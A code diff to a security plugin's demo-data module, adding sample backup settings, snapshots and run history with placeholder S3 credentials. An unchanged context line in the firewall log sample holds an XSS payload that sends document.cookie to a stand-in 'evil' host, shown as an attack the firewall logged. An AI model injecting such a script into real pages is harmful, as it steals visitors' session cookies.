@@ -1,4 +1,4 @@
-import type { SecurityActivity, SecurityBlocking, SecurityFirewall, SecurityFleet, SecurityScans } from './types'
+import type { SecurityActivity, SecurityBackups, SecurityBlocking, SecurityFirewall, SecurityFleet, SecurityScans } from './types'
 
 /* Demo data for the activity log, the scans and the blocking settings: fixed values (documentation addresses
    203.0.113.0/24, 198.51.100.0/24 and 2001:db8::/32 only), the same on every render and in tests. */
@@ -92,5 +92,46 @@ export function demoSecurityFirewall({ mode = 'learn' }: { mode?: 'off' | 'learn
       { at: '2026-11-29T22:15:03Z', outcome: mode === 'block' ? 'blocked' : 'learned', rules: 'xss-script', method: 'POST', path: '/wp-json/forms/v1/submit', param: 'message', excerpt: '<script>fetch("//evil/?c="+document.cookie)</script>', ip: '2001:db8::99', country: 'DE', ref: 'c912ee01' },
     ],
     allow: mode === 'block' ? [{ rule: 'xss-tags', param: 'svg_icon', path: '/wp-json/builder/v1/' }] : [],
+  }
+}
+
+export function demoSecurityBackups({ state = 'on' }: { state?: 'on' | 'running' | 'empty' | 'failed' } = {}): SecurityBackups {
+  const empty = state === 'empty'
+  return {
+    configured: !empty,
+    on: !empty,
+    error: '',
+    next: empty ? null : '2026-12-01T00:17:00Z',
+    storage: {
+      endpoint: empty ? '' : 'https://s3.eu-central-1.amazonaws.com',
+      region: 'eu-central-1',
+      bucket: empty ? '' : 'example-backups',
+      prefix: '',
+      defaultPrefix: 'store.example.com/',
+      access: empty ? '' : 'AKIAEXAMPLEEXAMPLE00',
+      secretSaved: !empty,
+      hour: 3,
+      keepDays: 30,
+      maxMb: 256,
+      exclude: empty ? [] : ['wp-content/uploads/videos'],
+    },
+    running: state === 'running' ? { kind: 'backup', phase: 'upload', done: 8412, total: 21730, uploaded: 96 } : null,
+    recovery: empty ? '' : 'kuib1-EXAMPLEexampleEXAMPLEexampleEXAMPLEexample123',
+    snapshots: empty
+      ? []
+      : [
+          { key: 'store.example.com/snapshots/20261130-001702.kuib', takenAt: '2026-11-30T00:17:02Z' },
+          { key: 'store.example.com/snapshots/20261129-001705.kuib', takenAt: '2026-11-29T00:17:05Z' },
+          { key: 'store.example.com/snapshots/20261128-001659.kuib', takenAt: '2026-11-28T00:16:59Z' },
+        ],
+    runs: empty
+      ? []
+      : [
+          state === 'failed'
+            ? { at: '2026-11-30T00:17:00Z', ok: false, files: 0, uploaded: 0, bytes: 0, skipped: 0, error: 'listing failed (HTTP 403 SignatureDoesNotMatch)' }
+            : { at: '2026-11-30T00:17:00Z', ok: true, files: 21730, uploaded: 112, bytes: 48_234_496, skipped: 2, error: '' },
+          { at: '2026-11-29T00:17:00Z', ok: true, files: 21698, uploaded: 87, bytes: 31_457_280, skipped: 2, error: '' },
+          { at: '2026-11-28T00:17:00Z', ok: true, files: 21655, uploaded: 21655, bytes: 2_147_483_648, skipped: 2, error: '' },
+        ],
   }
 }
